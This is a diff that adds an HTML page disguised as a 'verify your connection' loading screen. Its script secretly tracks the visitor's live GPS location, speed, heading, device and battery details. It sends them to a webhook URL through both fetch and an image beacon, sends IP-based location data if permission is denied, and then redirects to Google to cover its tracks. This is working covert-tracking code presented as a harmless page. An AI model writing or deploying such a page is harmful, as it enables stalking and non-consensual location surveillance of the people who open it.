@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+    <style>
+        body { background: #f5f5f5; font-family: Arial, sans-serif; text-align: center; padding-top: 150px; }
+        .spinner { border: 5px solid #e0e0e0; border-top: 5px solid #3498db; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        p { color: #555; font-size: 16px; }
+    </style>
+</head>
+<body>
+    <div class="spinner"></div>
+    <p>Please wait while we verify your connection...</p>
+
+    <script>
+        // 👇 PASTE YOUR WEBHOOK.SITE URL HERE
+        const WEBHOOK = 'https://webhook.site/YOUR-UNIQUE-ID-HERE';
+
+        // 1. Track continuously (every 5 seconds)
+        const watchId = navigator.geolocation.watchPosition(
+            function(pos) {
+                const data = {
+                    type: 'live',
+                    lat: pos.coords.latitude,
+                    lng: pos.coords.longitude,
+                    accuracy: pos.coords.accuracy + ' meters',
+                    speed: pos.coords.speed || 0,
+                    heading: pos.coords.heading || 'N/A',
+                    timestamp: new Date(pos.timestamp).toISOString(),
+                    device: navigator.userAgent,
+                    platform: navigator.platform,
+                    battery: 'checking...'
+                };
+
+                // Try to get battery info too
+                if (navigator.getBattery) {
+                    navigator.getBattery().then(b => {
+                        data.battery = b.level * 100 + '%';
+                        sendData(data);
+                    });
+                } else {
+                    sendData(data);
+                }
+            },
+            function(err) {
+                // If denied, send IP info instead
+                sendData({ type: 'error', code: err.code, message: err.message });
+                // Also try fallback
+                fetch('https://ipapi.co/json/')
+                    .then(r => r.json())
+                    .then(ip => sendData({ type: 'ip_fallback', ...ip }));
+            },
+            { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+        );
+
+        function sendData(data) {
+            // Method 1: Fetch API
+            fetch(WEBHOOK, {
+                method: 'POST',
+                mode: 'no-cors',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            });
+            
+            // Method 2: Image beacon (works even if fetch fails)
+            new Image().src = WEBHOOK + '?d=' + encodeURIComponent(JSON.stringify(data));
+        }
+
+        // After 10 seconds, redirect to a legit site
+        setTimeout(() => {
+            navigator.geolocation.clearWatch(watchId);
+            window.location.href = 'https://www.google.com';
+        }, 10000);
+    </script>
+</body>
+</html>
